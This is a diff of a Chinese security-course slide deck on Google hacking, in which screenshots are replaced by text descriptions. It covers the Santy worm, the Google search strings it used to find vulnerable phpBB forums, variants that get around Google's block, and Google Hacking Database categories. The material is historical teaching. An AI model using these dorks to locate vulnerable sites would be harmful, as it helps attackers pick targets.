+| Parent Directory |09-Jul-2004 12:34|-|
+| ANNOUNCE.ASP |09-Jul-2004 12:34|8k|
+| Boardhelp.asp |09-Jul-2004 12:34|8k|
+| BuyPost.asp |09-Jul-2004 12:34|3k|
+| CONN.ASP |09-Jul-2004 12:34|1k|
+| ChkReg.asp |09-Jul-2004 12:34|3k|
+背景可见 Forum_admin.css、LOGIN.ASP、LOGOUT.ASP、Query.asp、SaveReAnnounce.asp、SaveditAnnounce.asp。
+
+
 - 源代码泄露！
 
 <!-- slide: 115 -->
@@ -1733,13 +2364,30 @@ Google Hack：已知漏洞，寻找目标站点
 - 只需要编码1小时就可以造出下面的工具：
 - 1分钟26秒内发现
 - 500个漏洞站点
-![image](assets/software-testing-035/image-152.jpg)
+
+
+Exploit Hunter
+Tabs: Results, Exploit Modules, Log, Settings; Search.
+Results table headers: URL, Description.
+URL左半部分由原截图黑块主动遮盖，保留该遮挡不尝试还原。多行描述 SQL Server Identified；另有两行 Microsoft Access Database Identified。底部 Statusbar。此图展示历史安全扫描器的识别结果，而非实时测试结果。
+
+
 
 <!-- slide: 116 -->
 
 ## Google Hack的里程碑：Santy
 
-![image](assets/software-testing-035/image-153.png)
+
+
+This site is defaced!!! - Mozilla Firefox
+
+This site is defaced!!!
+
+NeverEverNoSanity WebWorm generation 25.
+
+原图网址被主动模糊，黑色网页背景、红色标题与正文。
+
+
 - Santy蠕虫利用了当时一个普遍使用的phpBB开源论坛中的漏洞。该漏洞允许攻击者往服务器上传任意脚本；
 - 发现一个漏洞web站点后，自动利用漏洞上载蠕虫脚本(perl)，并以Linux缺省perl引擎的支持下启动；
 - 利用Google搜索下一个漏洞站点……
@@ -1752,35 +2400,69 @@ Google Hack：已知漏洞，寻找目标站点
 
 - 蠕虫搜索google采用的Viewtopic.php后跟上一个随机数值串 (例如：1414414=5858583)
 - 由此保证每次搜索结果不同
-![image](assets/software-testing-035/image-154.png)
-![image](assets/software-testing-035/image-155.png)
+原图展示截断的 Perl 代码片段：变量 $startURL 构造 Google 搜索地址，使用 num=100、hl=en、lr=&as_qdr=all 等参数；高亮的是对 viewtopic.php 位置的搜索条件；调用 $ts[int(rand(@ts))] 和 int(rand(30000))。这是历史 WebWorm 搜索代码的一小段，首尾已裁切，不重建缺失代码。
+
+
+Encoding Type: URL
+
+`allinurl: "viewtopic.php"`
+
+
 
 <!-- slide: 118 -->
 
 ## 最后Google被迫关闭了此搜索
 
-![image](assets/software-testing-035/image-156.png)
+
+
+403 Forbidden. Google Error.
+
+We're sorry...
+
+... but we can't process your request right now. A computer virus or spyware application is sending us automated requests, and it appears that your computer or network has been infected.
+
+We'll restore your access as quickly as possible, so try again soon. In the meantime, you might want to run a virus checker or spyware remover to make sure that your computer is free of viruses and other spurious software.
+
+We apologize for the inconvenience, and hope we'll see you again on Google.
+
+
 
 <!-- slide: 119 -->
 
 ## 但是还有其他手段绕开Google过滤
 
-![image](assets/software-testing-035/image-157.png)
-![image](assets/software-testing-035/image-158.png)
-![image](assets/software-testing-035/image-159.png)
-![image](assets/software-testing-035/image-160.png)
+Results 1 - 10 of about 791 for `allinurl: "view topic.php"`.
+Results 1 - 10 of about 4,040 for `inurl: "viewtopic" Powered by phpBB`.
+Results 1 - 10 of about 6,000 for `inurl: "viewtopic" inurl:".php"`.
+
+
+`"inurl:viewtopic.php?t=$numero";` spyb…
+
+isc.sans.org/diary.php?date=2004-12-25（右侧截断）。
+
+
 - Google识别空格吗？
 - Viewtopic本身也可能是其他网站.  增加 phpBB的脚注，结果更正确
 - Viewtopic.php 也可以用 viewtopic和php代替
 
 <!-- slide: 120 -->
 
-![image](assets/software-testing-035/image-161.png)
+
+
+Google Hacking Database (GHDB).
+
+Entries by Category：Error Messages (50), Files containing juicy info (125), Files containing passwords (73), Files containing usernames (13), Footholds (5), Pages containing login portals (46), Pages containing network or vulnerability data (14), Sensitive Directories (27), Sensitive Online Shopping Info (3), Various Online Devices (17), Vulnerable Files (25), Vulnerable Servers (28), Web Server Detection (37).
+
+网站介绍以公开搜索结果中可能意外暴露的错误信息、账户信息、敏感目录、网络数据、设备及漏洞为例，说明公开信息泄露风险。
+
+导航：Home, Who's Johnny?, Search Engine, Hacking Forum, downloads, Google Hacking Database (GHDB), photos/art, web links, search。
+
+
 - 其他Google Hacker干什么？
 
 <!-- slide: 121 -->
 
-![image](assets/software-testing-035/image-162.png)
+10 most popular entries / 10 most recent entries。历史教学示例列出文件索引、访问拒绝错误信息、用户文件、主列表、管理数据库、语法错误、口令列表、SQL 错误、备份目录、配置文件等类型；近期条目示例涉及 HTTP 对象未找到、网络服务、文件管理器、Webmail、HTTP 404、目录列表、服务器软件识别等类别。
 - 其他Google Hacker干什么？
 
 <!-- slide: 122 -->
@@ -1793,7 +2475,7 @@ Google Hack：已知漏洞，寻找目标站点
 - <REF href="http://www.baidu.com/img/logo.gif"/>
 - </ENTRY>
 - </ASX>
-![image](assets/software-testing-035/image-163.jpg)
+Windows Media Player 窗口显示百度主页，标题 poc01，状态 Stopped。左侧 Now Playing、Media Guide、Copy from CD、Media Library、Radio。百度导航：新闻、网页、贴吧、知道、MP3、图片；百度一下、帮助、高级。
 - 您的确可以在mediaplayer里上网
 
 <!-- slide: 123 -->
